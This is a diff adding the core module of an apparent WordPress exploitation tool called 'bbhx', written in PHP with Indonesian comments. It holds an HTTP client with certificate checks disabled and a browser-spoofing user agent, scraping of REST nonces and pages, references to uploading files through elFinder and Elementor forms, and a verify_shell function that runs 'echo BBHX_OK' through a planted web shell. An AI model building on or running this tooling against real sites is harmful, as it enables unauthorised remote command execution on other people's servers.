@@ -1,0 +1,226 @@
+<?php
+/**
+ * bbhx — core
+ * helpers, output berwarna, class Http, state/verify, page helper
+ *
+ * Pecahan dari bbhx.php (monolith). Di-require oleh bbhx.php.
+ */
+
+// ------------------------------------------------------------------ helpers
+function has($hay, $needle) {
+    return $hay !== null && $hay !== false && strpos((string) $hay, (string) $needle) !== false;
+}
+function starts_with($s, $p) {
+    return strncmp((string) $s, (string) $p, strlen((string) $p)) === 0;
+}
+/** list option: "a,b,c" atau "@file.txt" */
+function arr($v) {
+    $v = trim((string) $v);
+    if ($v === '') return [];
+    if (starts_with($v, '@')) {
+        $f = substr($v, 1);
+        if (!is_file($f)) { fwrite(STDERR, "file tidak ditemukan: $f\n"); exit(1); }
+        $lines = file($f, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+        $out = [];
+        foreach ($lines as $l) { $l = trim($l); if ($l !== '' && $l[0] !== '#') $out[] = $l; }
+        return $out;
+    }
+    $out = [];
+    foreach (explode(',', $v) as $x) { $x = trim($x); if ($x !== '') $out[] = $x; }
+    return $out;
+}
+function record($k, $v) { global $G; $G['data'][$k] = $v; }
+
+// ------------------------------------------------------------------ output
+function col($s, $c) {
+    global $G;
+    if (!$G['color']) return (string) $s;
+    $map = ['r' => '31', 'g' => '32', 'y' => '33', 'b' => '34', 'm' => '35', 'c' => '36', 'w' => '37', 'br' => '90', 'B' => '1'];
+    $code = $map[$c] ?? '0';
+    return "\033[" . $code . 'm' . $s . "\033[0m";
+}
+function say($tag, $msg, $c = 'w') { global $G; if ($G['json']) return; fwrite(STDOUT, $tag . ' ' . col($msg, $c) . PHP_EOL); }
+function ok($m)   { say(col('[+]', 'g'), $m, 'g'); }
+function info($m) { say(col('[*]', 'c'), $m, 'w'); }
+function warn($m) { say(col('[!]', 'y'), $m, 'y'); }
+function bad($m)  { say(col('[-]', 'r'), $m, 'r'); }
+function dim($m)  { say(col('   .', 'br'), $m, 'br'); }
+function head($m) { global $G; if ($G['json']) return; fwrite(STDOUT, PHP_EOL . col('== ' . $m . ' ==', 'B') . PHP_EOL); }
+function dbg($m)  { global $G; if ($G['debug']) fwrite(STDERR, col('[dbg] ' . $m, 'br') . PHP_EOL); }
+
+// ------------------------------------------------------------------ HTTP
+class Http {
+    public $base;
+    public $cookieFile;
+    public $ua;
+    public $timeout;
+
+    public function __construct($base, $timeout = 20, $ua = '') {
+        $this->base = rtrim($base, '/');
+        $this->timeout = max(5, (int) $timeout);
+        $this->ua = $ua !== '' ? $ua
+            : 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36';
+        $this->cookieFile = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_' . md5($this->base) . '.jar';
+        @unlink($this->cookieFile);
+    }
+
+    public function u($path) { return $this->base . '/' . ltrim((string) $path, '/'); }
+
+    /** URL relatif (mis. hasil elFinder "/wp-content/plugins/.../lib/php/../files/x.php") -> absolut + rapikan ".." */
+    public function abs($url) {
+        $url = (string) $url;
+        if ($url === '') return '';
+        if (preg_match('#^https?://#i', $url)) return preg_replace('#/[^/]+/\.\./#', '/', $url);
+        $url = preg_replace('#/[^/]+/\.\./#', '/', $url);
+        if ($url[0] === '/') {
+            $p = parse_url($this->base);
+            $origin = ($p['scheme'] ?? 'http') . '://' . ($p['host'] ?? '') . (isset($p['port']) ? ':' . $p['port'] : '');
+            return $origin . $url;
+        }
+        return $this->base . '/' . ltrim($url, '/');
+    }
+
+    public function reset_cookies() { @unlink($this->cookieFile); }
+
+    public function has_cookie($needle) {
+        if (!is_file($this->cookieFile)) return false;
+        foreach (file($this->cookieFile, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES) as $line) {
+            if ($line === '') continue;
+            if ($line[0] === '#') {
+                if (starts_with($line, '#HttpOnly_')) $line = substr($line, 1);
+                else continue;
+            }
+            $parts = explode("\t", $line);
+            if (count($parts) >= 7 && has($parts[5], $needle)) return true;
+        }
+        return false;
+    }
+
+    public function request($url, $post = null, $files = null, $headers = []) {
+        $ch = curl_init();
+        $hdrs = [];
+        curl_setopt($ch, CURLOPT_HEADERFUNCTION, function ($ch, $h) use (&$hdrs) {
+            $p = explode(':', $h, 2);
+            if (count($p) === 2) $hdrs[strtolower(trim($p[0]))] = trim($p[1]);
+            return strlen($h);
+        });
+        curl_setopt_array($ch, [
+            CURLOPT_URL            => $url,
+            CURLOPT_RETURNTRANSFER => true,
+            CURLOPT_FOLLOWLOCATION => true,
+            CURLOPT_MAXREDIRS      => 10,
+            CURLOPT_TIMEOUT        => $this->timeout,
+            CURLOPT_CONNECTTIMEOUT => min(10, $this->timeout),
+            CURLOPT_USERAGENT      => $this->ua,
+            CURLOPT_COOKIEJAR      => $this->cookieFile,
+            CURLOPT_COOKIEFILE     => $this->cookieFile,
+            CURLOPT_ENCODING       => '',
+            CURLOPT_SSL_VERIFYPEER => false,
+            CURLOPT_SSL_VERIFYHOST => 0,
+            CURLOPT_HTTPHEADER     => array_values(array_filter($headers)),
+        ]);
+        if ($post !== null) {
+            curl_setopt($ch, CURLOPT_POST, true);
+            curl_setopt($ch, CURLOPT_POSTFIELDS, $post);
+        }
+        if ($files !== null) {
+            curl_setopt($ch, CURLOPT_POST, true);
+            curl_setopt($ch, CURLOPT_POSTFIELDS, $files);
+        }
+        $t0     = microtime(true);
+        $resp   = curl_exec($ch);
+        $t1     = microtime(true);
+        $code   = (int) curl_getinfo($ch, CURLINFO_RESPONSE_CODE);
+        $effUrl = (string) curl_getinfo($ch, CURLINFO_EFFECTIVE_URL);
+        $err    = curl_error($ch);
+        curl_close($ch);
+        if ($resp === false) {
+            dbg("curl error: $err ($url)");
+            return ['code' => 0, 'body' => '', 'headers' => $hdrs, 'url' => $effUrl ?: $url, 'error' => $err, 't0' => $t0, 't1' => $t1, 'time' => $t1 - $t0];
+        }
+        return ['code' => $code, 'body' => $resp, 'headers' => $hdrs, 'url' => $effUrl ?: $url, 'error' => null, 't0' => $t0, 't1' => $t1, 'time' => $t1 - $t0];
+    }
+}
+
+
+// ------------------------------------------------------------------ state & verify
+function state_file($base) { return sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_state_' . md5($base) . '.json'; }
+function load_state($base) {
+    $f = state_file($base);
+    if (!is_file($f)) return [];
+    $j = json_decode((string) file_get_contents($f), true);
+    return is_array($j) ? $j : [];
+}
+function save_state($base, array $s) {
+    file_put_contents(state_file($base), json_encode($s, JSON_PRETTY_PRINT));
+}
+
+function verify_shell(Http $h, $url) {
+    if (!$url) return false;
+    $r = $h->request($url . (has($url, '?') ? '&' : '?') . 'bbhx=' . urlencode('echo BBHX_OK'));
+    return $r['code'] === 200 && has($r['body'], 'BBHX_OK');
+}
+
+function get_rest_nonce(Http $h) {
+    $r = $h->request($h->u('/wp-admin/'));
+    if ($r['code'] === 200 && preg_match('/"nonce"\s*:\s*"([a-f0-9]+)"/', $r['body'], $m)) return $m[1];
+    $r2 = $h->request($h->u('/wp-admin/admin-ajax.php?action=rest-nonce'));
+    if ($r2['code'] === 200 && preg_match('/^[a-f0-9]{4,}$/', trim($r2['body']))) return trim($r2['body']);
+    return null;
+}
+
+
+function bbhx_fetch_page(Http $h, $url) {
+    static $cache = [];
+    $key = (string) $url;
+    if (!array_key_exists($key, $cache)) $cache[$key] = $h->request($key);
+    return $cache[$key];
+}
+
+/** daftar URL halaman yg mungkin memuat form Elementor (home, REST pages/posts, link homepage, sitemap) */
+function bbhx_page_urls(Http $h, $max = 40) {
+    $urls = [];
+    $add = function ($u) use (&$urls, $h, $max) {
+        if (count($urls) >= $max) return;
+        $u = html_entity_decode(trim((string) $u), ENT_QUOTES, 'UTF-8');
+        if ($u === '') return;
+        if (starts_with($u, '/')) $u = $h->abs($u);
+        if (!preg_match('#^https?://#i', $u)) return;
+        $hp = parse_url($h->base); $up = parse_url($u);
+        if (strcasecmp($hp['host'] ?? '', $up['host'] ?? '') !== 0) return;
+        if (preg_match('#/(wp-admin|wp-content|wp-includes|wp-json|wp-login\.php|xmlrpc\.php|feed)(/|$|\?)#i', $u)) return;
+        $urls[$u] = true;
+    };
+    $add($h->base . '/');
+    foreach (['pages' => 30, 'posts' => 10] as $type => $n) {
+        foreach (['/?rest_route=/wp/v2/' . $type, '/wp-json/wp/v2/' . $type] as $ep) {
+            $sep = has($ep, '?') ? '&' : '?';
+            $r = $h->request($h->u($ep . $sep . 'per_page=' . $n . '&_fields=id,link'));
+            if ($r['code'] !== 200) continue;
+            $j = json_decode($r['body'], true);
+            if (!is_array($j)) continue;
+            foreach ($j as $p) { if (!empty($p['link'])) $add($p['link']); }
+            break; // endpoint ini jalan
+        }
+    }
+    if (count($urls) <= 1) {
+        // REST mati/diblok -> fallback: link internal di homepage + sitemap
+        $home = bbhx_fetch_page($h, $h->base . '/');
+        if (preg_match_all('/href=["\']([^"\']+)["\']/i', $home['body'], $m)) {
+            foreach ($m[1] as $u) $add($u);
+        }
+        foreach (['/wp-sitemap.xml', '/sitemap.xml', '/sitemap_index.xml'] as $sm) {
+            $r = $h->request($h->u($sm));
+            if ($r['code'] === 200 && has($r['body'], '<loc>')) {
+                if (preg_match_all('#<loc>\s*([^<\s]+)\s*</loc>#i', $r['body'], $m)) {
+                    foreach ($m[1] as $u) $add($u);
+                }
+                break;
+            }
+        }
+    }
+    return array_keys($urls);
+}
+
+/** kirim submit form Elementor; $files = ['form_fields[file][1]' => CURLFile|CURLStringFile, ...] */
+
